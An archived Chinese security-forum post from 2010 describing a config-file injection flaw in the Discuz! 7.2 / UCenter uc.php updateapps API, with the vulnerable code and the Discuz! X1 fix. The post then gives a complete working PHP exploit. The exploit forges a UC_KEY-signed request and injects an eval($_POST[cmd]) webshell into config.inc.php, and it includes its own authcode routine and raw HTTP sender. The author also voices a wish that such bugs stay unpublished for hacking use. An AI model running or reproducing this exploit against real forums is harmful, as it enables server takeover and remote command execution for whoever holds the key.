@@ -1,0 +1,281 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Discuz! 7.2及以下版本及各uc产品api接口Get webshell漏洞</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Discuz! 7.2及以下版本及各uc产品api接口Get webshell漏洞</h1>
+
+<div class="meta">
+
+作者：oldjun
+
+<br>
+
+发布时间：2010-11-01 21:28:11
+
+<br>
+
+浏览：4486
+
+&nbsp;&nbsp;
+
+评论：0
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Discuz! 7.2及以下版本及各uc产品api接口Get webshell漏洞</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2010-11-01 21:28:11</span>
+<span class="meta_comments"><a href="articles-1364.html#comments">0</a></span>
+                        <span class="meta_author"><a href="members-profile-55.html" title="oldjun" rel="author" class="article-meta-data"><i class="fa fa-user"></i>oldjun</a></span>
+                        <span class="meta_eyes">4486</span>
+                                                                    </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">对于dz，我们比较关心的是拿shell，但dz的东西想拿shell太难太难了，上一篇文章的末尾铺垫了下，所以这篇文章也算不上马后炮了...这个漏洞已经在discuz! x1版本悄悄给补上了，但是7.2及以下含有uc接口的版本的均没有补。<br>
+<br>
+这个漏洞其实也是老漏洞，去年大家就已经知道了，是二次写配置文件的漏洞，就是年初《创始人通过后台ucenter拿shell漏洞》（<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fblog%2Findex.php%2Farchives%2F59%2F" target="_blank">http://www.oldjun.com/blog/index.php/archives/59/</a>）的另外的利用办法。 很多人知道了，uc.php里的代码跟那个setting.inc.php相仿，但是dz官方在修复后台的时候没有同时对此进行修复，于是使这个漏洞一直存在至今。<br>
+<br>
+当然，漏洞是依旧是鸡肋的，想要利用这个漏洞，必须满足两点条件：<br>
+<br>
+1.必须知道UC_KEY，通常在配置文件里，或者ucenter的原始（没有经过修改的）数据库（应用）中；<br>
+<br>
+2.配置文件config.inc.php必须可写。<br>
+<br>
+好了，看看代码吧：<div id="code0"><pre><code class="php">...<br>
+function updateapps($get, $post) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; global $_DCACHE;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!API_UPDATEAPPS) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return API_RETURN_FORBIDDEN;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $UC_API = $post['UC_API'];<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(empty($post) || empty($UC_API)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return API_RETURN_SUCCEED;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $cachefile = $this-&gt;appdir.'./uc_client/data/cache/apps.php';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $fp = fopen($cachefile, 'w');<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $s = "&lt;?php\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $s .= '$_CACHE[\'apps\'] = '.var_export($post, TRUE).";\r\n";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; fwrite($fp, $s);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; fclose($fp);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(is_writeable($this-&gt;appdir.'./config.inc.php')) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $configfile = trim(file_get_contents($this-&gt;appdir.'./config.inc.php'));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $configfile = substr($configfile, -2) == '?&gt;' ? substr($configfile, 0, -2) : $configfile;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $configfile = preg_replace("/define\('UC_API',\s*'.*?'\);/i", "define('UC_API', '$UC_API');", $configfile);//这里的问题<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if($fp = @fopen($this-&gt;appdir.'./config.inc.php', 'w')) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @fwrite($fp, trim($configfile));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; @fclose($fp);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; global $_DCACHE;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; require_once $this-&gt;appdir.'./forumdata/cache/cache_settings.php';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; require_once $this-&gt;appdir.'./include/cache.func.php';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; foreach($post as $appid =&gt; $app) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if(!empty($app['viewprourl'])) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $_DCACHE['settings']['ucapp'][$appid]['viewprourl'] = $app['url'].$app['viewprourl'];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; updatesettings();<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return API_RETURN_SUCCEED;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+...</code></pre></div>怎么修复，discuz! x1里是这么修复的：<div id="code1"><pre><code class="php">$configfile = preg_replace("/define\('UC_API',\s*'.*?'\);/i", "define('UC_API', '".addslashes($UC_API)."');", $configfile);</code></pre></div>具体我就不详细分析了，以前就讲过，大家可以看我之前那篇博文：<a href="https://www.t00ls.com/link.html?url=https%3A%2F%2Fwww.oldjun.com%2Fblog%2Findex.php%2Farchives%2F59%2F" target="_blank">http://www.oldjun.com/blog/index.php/archives/59/</a><br>
+<br>
+好久没看dz了，曾经的、保留很久的get webshell的漏洞基本都一个个被公布，然后被补上了...希望大家还是留点有用的漏洞吧，不然真没的玩啦（如果在后台还有的话）...<br>
+<br>
+给出一个Exp：<div id="code2"><pre><code class="php">&lt;?php<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $timestamp = time()+10*3600;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $host="bbs.xxxxxx.com";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $uc_key="A1v8Z5Z7feZdmfcd72J5C5V8hc8dM4F6V2g0h5ofXdS6jcm1C78bZede39z51610";<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $code=urlencode(_authcode("time=$timestamp&amp;action=updateapps", 'ENCODE', $uc_key));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $cmd1='&lt;?xml version="1.0" encoding="ISO-8859-1"?&gt;<br>
+&lt;root&gt;<br>
+ &lt;item id="UC_API"&gt;xxx\');eval($_POST[cmd]);//&lt;/item&gt;<br>
+&lt;/root&gt;';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $cmd2='&lt;?xml version="1.0" encoding="ISO-8859-1"?&gt;<br>
+&lt;root&gt;<br>
+ &lt;item id="UC_API"&gt;aaa&lt;/item&gt;<br>
+&lt;/root&gt;';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $html1 = send($cmd1);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo $html1;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $html2 = send($cmd2);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; echo $html2;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+&nbsp; &nbsp; &nbsp; &nbsp; <br>
+function send($cmd){<br>
+&nbsp; &nbsp; &nbsp; &nbsp; global $host,$code;<br>
+&nbsp; &nbsp; $message = "POST /api/uc.php?code=".$code."&nbsp;&nbsp;HTTP/1.1\r\n";<br>
+&nbsp; &nbsp; $message .= "Accept: */*\r\n";<br>
+&nbsp; &nbsp; $message .= "Referer: ".$host."\r\n";<br>
+&nbsp; &nbsp; $message .= "Accept-Language: zh-cn\r\n";<br>
+&nbsp; &nbsp; $message .= "Content-Type: application/x-www-form-urlencoded\r\n";<br>
+&nbsp; &nbsp; $message .= "User-Agent: Mozilla/4.0 (compatible; MSIE 6.00; Windows NT 5.1; SV1)\r\n";<br>
+&nbsp; &nbsp; $message .= "Host: ".$host."\r\n";<br>
+&nbsp; &nbsp; $message .= "Content-Length: ".strlen($cmd)."\r\n";<br>
+&nbsp; &nbsp; $message .= "Connection: Close\r\n\r\n";<br>
+&nbsp; &nbsp; $message .= $cmd;<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; $fp = fsockopen($host, 80);<br>
+&nbsp; &nbsp; fputs($fp, $message);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; $resp = '';<br>
+<br>
+&nbsp; &nbsp; while ($fp &amp;&amp; !feof($fp))<br>
+&nbsp; &nbsp;&nbsp; &nbsp;&nbsp;&nbsp;$resp .= fread($fp, 1024);<br>
+&nbsp; &nbsp; <br>
+&nbsp; &nbsp; return $resp;<br>
+}<br>
+<br>
+function _authcode($string, $operation = 'DECODE', $key = '', $expiry = 0) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $ckey_length = 4;<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $key = md5($key ? $key : UC_KEY);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $keya = md5(substr($key, 0, 16));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $keyb = md5(substr($key, 16, 16));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $keyc = $ckey_length ? ($operation == 'DECODE' ? substr($string, 0, $ckey_length): substr(md5(microtime()), -$ckey_length)) : '';<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $cryptkey = $keya.md5($keya.$keyc);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $key_length = strlen($cryptkey);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $string = $operation == 'DECODE' ? base64_decode(substr($string, $ckey_length)) : sprintf('%010d', $expiry ? $expiry + time() : 0).substr(md5($string.$keyb), 0, 16).$string;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $string_length = strlen($string);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $result = '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $box = range(0, 255);<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; $rndkey = array();<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for($i = 0; $i &lt;= 255; $i++) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $rndkey[$i] = ord($cryptkey[$i % $key_length]);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for($j = $i = 0; $i &lt; 256; $i++) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $j = ($j + $box[$i] + $rndkey[$i]) % 256;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tmp = $box[$i];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $box[$i] = $box[$j];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $box[$j] = $tmp;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; for($a = $j = $i = 0; $i &lt; $string_length; $i++) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $a = ($a + 1) % 256;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $j = ($j + $box[$a]) % 256;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $tmp = $box[$a];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $box[$a] = $box[$j];<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $box[$j] = $tmp;<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; $result .= chr(ord($string[$i]) ^ ($box[($box[$a] + $box[$j]) % 256]));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+&nbsp; &nbsp; &nbsp; &nbsp; if($operation == 'DECODE') {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; if((substr($result, 0, 10) == 0 || substr($result, 0, 10) - time() &gt; 0) &amp;&amp; substr($result, 10, 16) == substr(md5(substr($result, 26).$keyb), 0, 16)) {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return substr($result, 26);<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return '';<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; }<br>
+&nbsp; &nbsp; &nbsp; &nbsp; } else {<br>
+&nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; &nbsp; return $keyc.str_replace('=', '', base64_encode($result));<br>
+&nbsp; &nbsp; &nbsp; &nbsp; }<br>
+<br>
+}<br>
+?&gt;</code></pre></div></div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/00/55_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-55.html"><span class="gif_sparkles" style="color: #000000; text-shadow: 2px 2px 5px #00FF00; font-weight: 800;">oldjun</span></a><span class="posts">132篇文章</span><span class="posts">575篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn"></span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
